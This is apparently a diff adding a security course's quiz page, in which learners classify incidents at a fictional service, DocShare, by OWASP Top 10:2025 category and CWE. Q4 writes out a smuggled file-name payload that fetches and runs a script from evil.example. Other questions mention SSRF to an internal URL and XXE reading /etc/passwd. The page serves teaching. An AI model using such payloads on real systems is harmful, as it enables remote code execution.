@@ -1,0 +1,414 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Name the category, name the weakness</title>
+<meta name="claude:search" content="Self-learning assignment page of an application security course, session 1, module 02: Name the category, name the weakness. Learners answer questions in the page and export their answers to a Markdown file.">
+<link rel="preconnect" href="https://fonts.googleapis.com"><link href="https://fonts.googleapis.com/css2?family=Outfit:wght@700&family=Inter:wght@400;600;700&family=JetBrains+Mono&display=swap" rel="stylesheet">
+<style>:root{color-scheme:light dark;--bg:light-dark(#ffffff,#0f1622);--ink:light-dark(#141d2b,#e4eaf2);--muted:light-dark(#4a5768,#a7b3c4);--band:#141d2b;--band-ink:#e4eaf2;--acc:#9fef00;--acc-ink:#141d2b;--link:light-dark(#1f6feb,#7cb7ff);--soft:light-dark(#f2f5f9,#172131);--line:light-dark(#d9e0e8,#2a3647);--warn:light-dark(#fff4d6,#33290f);--warn-line:#e0a800;--tip:light-dark(#e9f9d8,#1b2a12);--tip-line:#5fa800;--note:light-dark(#e6f0ff,#14233b);--note-line:#1f6feb}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);font:16.5px/1.65 Inter,system-ui,-apple-system,"Segoe UI",sans-serif;overflow-x:clip}
+pre,.scroll{overflow-x:auto}code{overflow-wrap:break-word}html{scroll-padding-top:64px}
+a{color:var(--link)}
+header{background:var(--band);color:var(--band-ink);padding:36px 20px 28px}
+header .in,main,.bar .in{max-width:860px;margin:0 auto}
+header .crumb{margin:0 0 8px;font-size:14px;color:#a7b3c4}
+header .crumb b{color:var(--acc);font-weight:600}
+header h1{font:700 clamp(30px,5.5vw,46px)/1.08 Outfit,Inter,sans-serif;margin:0 0 10px;color:#fff}
+header .meta{display:flex;flex-wrap:wrap;gap:8px;font-size:14px;margin:0}
+header .meta span{background:#22304a;border-radius:999px;padding:3px 12px}
+.bar{position:sticky;top:0;z-index:5;background:var(--bg);border-bottom:1px solid var(--line)}
+.bar .in{display:flex;align-items:center;gap:4px;padding:0 12px;flex-wrap:wrap}
+.bar a.tab{padding:12px 14px;min-height:44px;color:var(--ink);text-decoration:none;font-weight:600;border-bottom:3px solid transparent}
+.bar a.tab[aria-current]{border-color:var(--acc)}
+.bar a.tab:hover,.bar a.tab:focus-visible{border-color:var(--muted);outline:none}
+.bar .grow{flex:1}
+.bar .count{font-size:14px;color:var(--muted);margin-right:8px}
+main{padding:8px 20px 80px}
+h2{font:700 26px/1.2 Outfit,Inter,sans-serif;margin:44px 0 12px}
+h3{font:700 20px/1.3 Outfit,Inter,sans-serif;margin:30px 0 8px}
+h4{font-size:17px;margin:22px 0 6px}
+p,li{max-width:72ch}
+code{font:14px/1.5 "JetBrains Mono",ui-monospace,Menlo,Consolas,monospace;background:var(--soft);padding:1px 5px;border-radius:4px}
+pre{background:#0d1117;color:#e6edf3;padding:14px 16px;border-radius:8px;font:13.5px/1.55 "JetBrains Mono",ui-monospace,Menlo,Consolas,monospace;border:1px solid #2a3647}
+pre code{background:none;padding:0;color:inherit;font:inherit;white-space:pre-wrap;overflow-wrap:anywhere}
+pre{white-space:pre-wrap;overflow-wrap:anywhere}
+.codehilite{margin:16px 0}.codehilite pre{margin:0}
+table{border-collapse:collapse;width:100%;font-size:15px;margin:16px 0}
+th,td{text-align:left;vertical-align:top;padding:8px 10px;border-bottom:1px solid var(--line)}
+th{background:var(--soft)}
+figure{margin:24px 0;background:#fff;border:1px solid var(--line);border-radius:10px;padding:12px}
+figure img{display:block;width:100%;height:auto}
+figcaption{font-size:13px;color:#4a5768;margin-top:8px}
+blockquote{margin:16px 0;padding:8px 16px;border-left:4px solid var(--line);background:var(--soft);border-radius:0 6px 6px 0}
+.admonition{margin:18px 0;padding:10px 16px;border-left:4px solid var(--note-line);background:var(--note);border-radius:0 8px 8px 0}
+.admonition p{margin:6px 0}
+.admonition-title{font-weight:700}
+.admonition.tip{border-color:var(--tip-line);background:var(--tip)}
+.admonition.warning,.admonition.danger{border-color:var(--warn-line);background:var(--warn)}
+details{margin:12px 0;border:1px solid var(--line);border-radius:8px;padding:8px 14px;background:var(--soft)}
+details summary{cursor:pointer;font-weight:600;min-height:28px}
+hr{border:0;border-top:1px solid var(--line);margin:32px 0}
+.next{margin-top:48px;padding:18px 20px;border:1px solid var(--line);border-radius:10px;display:flex;justify-content:space-between;gap:12px;flex-wrap:wrap;align-items:center}
+.btn{display:inline-flex;align-items:center;justify-content:center;min-height:44px;padding:0 18px;border-radius:8px;border:1px solid var(--line);background:var(--soft);color:var(--ink);font:600 15px Inter,system-ui,sans-serif;cursor:pointer;text-decoration:none}
+.btn.go{background:var(--acc);border-color:var(--acc);color:var(--acc-ink)}
+.btn:focus-visible,input:focus-visible,textarea:focus-visible,select:focus-visible{outline:3px solid var(--link);outline-offset:2px}
+@media(max-width:600px){table{font-size:13px}main{padding:8px 14px 64px}h2{font-size:23px}}
+@media print{.bar,.next,.submit .actions{display:none}header{background:none;color:#000}header h1{color:#000}}
+@media(max-width:600px){.bar .in{flex-wrap:nowrap;padding:0 6px}.bar a.tab{padding:12px 8px}.bar .count{font-size:13px;margin-right:4px}.bar .btn{padding:0 12px}}
+code,pre{font-variant-ligatures:none;font-feature-settings:"liga" 0,"calt" 0}
+figure a{display:block}figure .zoom{display:none;font-size:12px;color:#4a5768}
+@media(max-width:700px){figure .zoom{display:inline}}
+.toc{display:none}
+.toc-m{margin:16px 0 8px}.toc-m summary{font-weight:600}.toc-m ol{margin:8px 0 4px;padding-left:0;list-style:none}.toc-m li{margin:4px 0}.toc-m li.l3{padding-left:16px;font-size:15px}.toc-m a{text-decoration:none}
+@media(min-width:1200px){
+header .in,.bar .in,main{max-width:1180px}
+.layout{display:grid;grid-template-columns:minmax(0,860px) 260px;gap:48px;justify-content:space-between}
+.toc-m{display:none}
+.toc{display:block;position:sticky;top:64px;align-self:start;max-height:calc(100vh - 88px);overflow-y:auto;margin-top:36px;padding:4px 0 4px 16px;border-left:1px solid var(--line);font-size:14px;line-height:1.4}
+.toc .toc-h{margin:0 0 10px;font-size:12px;font-weight:700;letter-spacing:.06em;text-transform:uppercase;color:var(--muted)}
+.toc ol{list-style:none;margin:0;padding:0}
+.toc li{margin:0}
+.toc li.l3{padding-left:14px}
+.toc a{display:block;padding:5px 8px;margin-left:-9px;border-left:2px solid transparent;color:var(--muted);text-decoration:none;border-radius:0 6px 6px 0}
+.toc li.l3 a{font-size:13.5px}
+.toc a:hover{color:var(--ink);background:var(--soft)}
+.toc a[aria-current]{color:var(--ink);font-weight:600;border-left-color:var(--acc);background:var(--soft)}
+}
+@media print{.toc,.toc-m{display:none}}
+.field{margin:14px 0 22px;padding:14px 16px;border:1px solid var(--line);border-radius:10px;background:var(--soft)}
+.field>.lbl,.field legend{display:block;font-weight:600;font-size:15px;margin:0 0 8px;padding:0}
+fieldset.field{min-inline-size:0}
+.opts{display:flex;flex-wrap:wrap;gap:8px}
+.opts label{display:inline-flex;align-items:center;gap:8px;min-height:40px;padding:6px 12px;border:1px solid var(--line);border-radius:999px;background:var(--bg);cursor:pointer;font-size:15px}
+.opts input{width:18px;height:18px;margin:0;accent-color:#5fa800}
+.opts label:has(input:checked){border-color:#5fa800;box-shadow:inset 0 0 0 1px #5fa800;background:var(--tip)}
+.field input[type=text],.field textarea,.field select,.submit input{width:100%;font:16px/1.5 Inter,system-ui,sans-serif;color:var(--ink);background:var(--bg);border:1px solid var(--line);border-radius:8px;padding:10px 12px}
+.field select{max-width:100%;min-height:44px}
+.field textarea{resize:vertical;min-height:90px}
+.field textarea.mono{font:14px/1.5 "JetBrains Mono",ui-monospace,Menlo,Consolas,monospace}
+.field .hint{font-size:13px;color:var(--muted);margin:6px 0 0}
+.field.done{border-color:#5fa800}
+.submit{margin-top:48px;padding:20px;border-radius:12px;background:var(--band);color:var(--band-ink)}
+.submit h2{color:#fff;margin-top:0}
+.submit p{color:#c9d3e0}
+.submit label{font-weight:600;display:block;margin:12px 0 6px}
+.submit input{max-width:420px;background:#0f1622;color:#fff;border-color:#3a4a63}
+.submit .actions{display:flex;flex-wrap:wrap;gap:10px;margin:16px 0 8px}
+.submit .btn{background:#22304a;border-color:#3a4a63;color:#fff}
+.submit .btn.go{background:var(--acc);border-color:var(--acc);color:var(--acc-ink)}
+.submit textarea{width:100%;min-height:220px;margin-top:10px;font:13px/1.5 "JetBrains Mono",ui-monospace,Menlo,monospace;background:#0f1622;color:#e4eaf2;border:1px solid #3a4a63;border-radius:8px;padding:10px}
+.submit .msg{min-height:24px;font-size:14px;color:var(--acc)}
+.submit [hidden]{display:none}
+.opts input{flex:none}
+</style>
+</head>
+<body data-module="S01-M02" data-title="Name the category, name the weakness" data-session="Session 1: Secure design principles" data-module-title="02 OWASP Top 10:2025">
+<header><div class="in"><p class="crumb"><b>Session 1</b> · Secure design principles · Module 02</p><h1>Name the category, name the weakness</h1><p class="meta"><span>Assignment</span><span>About 15 min</span><span>Quiz</span><span>Pass mark 80%</span></p></div></header>
+<nav class="bar"><div class="in"><a class="tab" href="theory.html">Theory</a><a class="tab" href="assignment.html" aria-current="page">Assignment</a><span class="grow"></span><span class="count" id="count"></span><a class="btn go" href="#submit">Export</a></div></nav>
+<main><div class="layout">
+<article>
+<details class="toc-m"><summary>On this page</summary><ol><li class="l2"><a href="#goal">Goal</a></li><li class="l2"><a href="#how-to-answer">How to answer</a></li><li class="l2"><a href="#incidents">Incidents</a></li><li class="l2"><a href="#submit">Submit your answers</a></li></ol></details>
+<h2 id="goal">Goal</h2>
+<p>Show that you can place a real incident in the right OWASP Top 10:2025 category and name the CWE behind it, the way you will tag every finding you report as an AppSec engineer.</p>
+<h2 id="how-to-answer">How to answer</h2>
+<p>For each incident:</p>
+<ol>
+<li>Choose the <strong>Top 10:2025 category</strong> that matches the <strong>root cause</strong>, not only the final damage.</li>
+<li>Choose the <strong>CWE</strong> from the dropdown. It lists the shortlist below, which has more CWEs than incidents, so some are not used. You do not need to know CWE numbers by heart: read the names.</li>
+<li>Write a <strong>one-line reason</strong> that names the root cause, for example "the server trusts X from the client" or "nothing limits Y".</li>
+</ol>
+<p>Each incident has one best category and one best CWE.</p>
+<div class="scroll"><table>
+<thead>
+<tr>
+<th>CWE</th>
+<th>Name</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>CWE-78</td>
+<td>OS Command Injection</td>
+</tr>
+<tr>
+<td>CWE-79</td>
+<td>Cross-site Scripting</td>
+</tr>
+<tr>
+<td>CWE-89</td>
+<td>SQL Injection</td>
+</tr>
+<tr>
+<td>CWE-209</td>
+<td>Generation of Error Message Containing Sensitive Information</td>
+</tr>
+<tr>
+<td>CWE-307</td>
+<td>Improper Restriction of Excessive Authentication Attempts</td>
+</tr>
+<tr>
+<td>CWE-330</td>
+<td>Use of Insufficiently Random Values</td>
+</tr>
+<tr>
+<td>CWE-502</td>
+<td>Deserialization of Untrusted Data</td>
+</tr>
+<tr>
+<td>CWE-532</td>
+<td>Insertion of Sensitive Information into Log File</td>
+</tr>
+<tr>
+<td>CWE-565</td>
+<td>Reliance on Cookies without Validation and Integrity Checking</td>
+</tr>
+<tr>
+<td>CWE-611</td>
+<td>Improper Restriction of XML External Entity Reference</td>
+</tr>
+<tr>
+<td>CWE-636</td>
+<td>Not Failing Securely ('Failing Open')</td>
+</tr>
+<tr>
+<td>CWE-639</td>
+<td>Authorization Bypass Through User-Controlled Key</td>
+</tr>
+<tr>
+<td>CWE-778</td>
+<td>Insufficient Logging</td>
+</tr>
+<tr>
+<td>CWE-798</td>
+<td>Use of Hard-coded Credentials</td>
+</tr>
+<tr>
+<td>CWE-799</td>
+<td>Improper Control of Interaction Frequency</td>
+</tr>
+<tr>
+<td>CWE-916</td>
+<td>Use of Password Hash With Insufficient Computational Effort</td>
+</tr>
+<tr>
+<td>CWE-918</td>
+<td>Server-Side Request Forgery (SSRF)</td>
+</tr>
+<tr>
+<td>CWE-1004</td>
+<td>Sensitive Cookie Without 'HttpOnly' Flag</td>
+</tr>
+<tr>
+<td>CWE-1395</td>
+<td>Dependency on Vulnerable Third-Party Component</td>
+</tr>
+</tbody>
+</table></div>
+<details>
+<summary>Hint: how to find the root cause</summary>
+<p>Ask "what would the developer have to change to stop this?". If the answer is a setting, think configuration. If it is a missing rule in the specification, think design. If it is what the code does inside a <code>catch</code> or an <code>else</code>, think exceptional conditions. The theory page lists typical CWEs under each category.</p>
+</details>
+<h2 id="incidents">Incidents</h2>
+<p><strong>Q1.</strong> DocShare shows a preview card when someone pastes a link into a comment: the server fetches the page and shows its title and first lines. A user pastes <code>http://10.0.3.7:8080/admin/users</code>, and the card shows the first lines of an internal admin page that is not reachable from the internet.</p>
+<div class="field" data-field="Q1.cat" data-type="select" data-label="Q1 Link preview: category"><label class="lbl" for="f-Q1-cat">Q1 Link preview: category</label><select id="f-Q1-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q1.cwe" data-type="select" data-label="Q1 Link preview: CWE"><label class="lbl" for="f-Q1-cwe">Q1 Link preview: CWE</label><select id="f-Q1-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q1.why" data-type="text" data-label="Q1 Link preview: reason in one line"><label class="lbl" for="f-Q1-why">Q1 Link preview: reason in one line</label><input type="text" id="f-Q1-why" autocomplete="off"></div>
+<p><strong>Q2.</strong> A database backup leaked. Within one day, attackers recovered 70% of the DocShare passwords in it. The passwords were stored as SHA-1 hashes with no salt.</p>
+<div class="field" data-field="Q2.cat" data-type="select" data-label="Q2 Leaked password hashes: category"><label class="lbl" for="f-Q2-cat">Q2 Leaked password hashes: category</label><select id="f-Q2-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q2.cwe" data-type="select" data-label="Q2 Leaked password hashes: CWE"><label class="lbl" for="f-Q2-cwe">Q2 Leaked password hashes: CWE</label><select id="f-Q2-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q2.why" data-type="text" data-label="Q2 Leaked password hashes: reason in one line"><label class="lbl" for="f-Q2-why">Q2 Leaked password hashes: reason in one line</label><input type="text" id="f-Q2-why" autocomplete="off"></div>
+<p><strong>Q3.</strong> The "Send link by SMS" button has no limit per user or per day. A script used it to send 40,000 text messages to premium-rate phone numbers in one night, and DocShare paid the bill.</p>
+<div class="field" data-field="Q3.cat" data-type="select" data-label="Q3 SMS button: category"><label class="lbl" for="f-Q3-cat">Q3 SMS button: category</label><select id="f-Q3-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q3.cwe" data-type="select" data-label="Q3 SMS button: CWE"><label class="lbl" for="f-Q3-cwe">Q3 SMS button: CWE</label><select id="f-Q3-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q3.why" data-type="text" data-label="Q3 SMS button: reason in one line"><label class="lbl" for="f-Q3-why">Q3 SMS button: reason in one line</label><input type="text" id="f-Q3-why" autocomplete="off"></div>
+<p><strong>Q4.</strong> The thumbnail worker runs <code>exec("convert " + fileName + " thumb.png")</code>. A user uploads a file named <code>cat.png; curl -s evil.example | sh</code>, and the worker downloads and runs the attacker's script.</p>
+<div class="field" data-field="Q4.cat" data-type="select" data-label="Q4 Thumbnail file name: category"><label class="lbl" for="f-Q4-cat">Q4 Thumbnail file name: category</label><select id="f-Q4-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q4.cwe" data-type="select" data-label="Q4 Thumbnail file name: CWE"><label class="lbl" for="f-Q4-cwe">Q4 Thumbnail file name: CWE</label><select id="f-Q4-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q4.why" data-type="text" data-label="Q4 Thumbnail file name: reason in one line"><label class="lbl" for="f-Q4-why">Q4 Thumbnail file name: reason in one line</label><input type="text" id="f-Q4-why" autocomplete="off"></div>
+<p><strong>Q5.</strong> For storage upgrades, the payment provider answers <code>approved</code>, <code>declined</code> or, rarely, <code>pending_review</code>. DocShare's code rejects the upgrade only <code>if (status === 'declined')</code> and activates it in every other case. Several upgrades that the bank later refused stayed active.</p>
+<div class="field" data-field="Q5.cat" data-type="select" data-label="Q5 Payment status: category"><label class="lbl" for="f-Q5-cat">Q5 Payment status: category</label><select id="f-Q5-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q5.cwe" data-type="select" data-label="Q5 Payment status: CWE"><label class="lbl" for="f-Q5-cwe">Q5 Payment status: CWE</label><select id="f-Q5-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q5.why" data-type="text" data-label="Q5 Payment status: reason in one line"><label class="lbl" for="f-Q5-why">Q5 Payment status: reason in one line</label><input type="text" id="f-Q5-why" autocomplete="off"></div>
+<p><strong>Q6.</strong> DocShare makes previews of <code>.docx</code> files, which are ZIP files full of XML. The XML parser is left with external entities turned on. A crafted file makes the preview show the contents of <code>/etc/passwd</code> from the server.</p>
+<div class="field" data-field="Q6.cat" data-type="select" data-label="Q6 .docx preview: category"><label class="lbl" for="f-Q6-cat">Q6 .docx preview: category</label><select id="f-Q6-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q6.cwe" data-type="select" data-label="Q6 .docx preview: CWE"><label class="lbl" for="f-Q6-cwe">Q6 .docx preview: CWE</label><select id="f-Q6-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q6.why" data-type="text" data-label="Q6 .docx preview: reason in one line"><label class="lbl" for="f-Q6-why">Q6 .docx preview: reason in one line</label><input type="text" id="f-Q6-why" autocomplete="off"></div>
+<p><strong>Q7.</strong> A scanner finds that the thumbnail worker bundles an image library version from 2019 with a public CVE for remote code execution. The worker's container image has not been rebuilt for two years.</p>
+<div class="field" data-field="Q7.cat" data-type="select" data-label="Q7 Old image library: category"><label class="lbl" for="f-Q7-cat">Q7 Old image library: category</label><select id="f-Q7-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q7.cwe" data-type="select" data-label="Q7 Old image library: CWE"><label class="lbl" for="f-Q7-cwe">Q7 Old image library: CWE</label><select id="f-Q7-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q7.why" data-type="text" data-label="Q7 Old image library: reason in one line"><label class="lbl" for="f-Q7-why">Q7 Old image library: reason in one line</label><input type="text" id="f-Q7-why" autocomplete="off"></div>
+<p><strong>Q8.</strong> The login form has no limit on attempts. Over one night, one IP address tried the password <code>Docshare2025!</code> against 3,000 different accounts and got into 14 of them.</p>
+<div class="field" data-field="Q8.cat" data-type="select" data-label="Q8 One password, 3,000 accounts: category"><label class="lbl" for="f-Q8-cat">Q8 One password, 3,000 accounts: category</label><select id="f-Q8-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q8.cwe" data-type="select" data-label="Q8 One password, 3,000 accounts: CWE"><label class="lbl" for="f-Q8-cwe">Q8 One password, 3,000 accounts: CWE</label><select id="f-Q8-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive 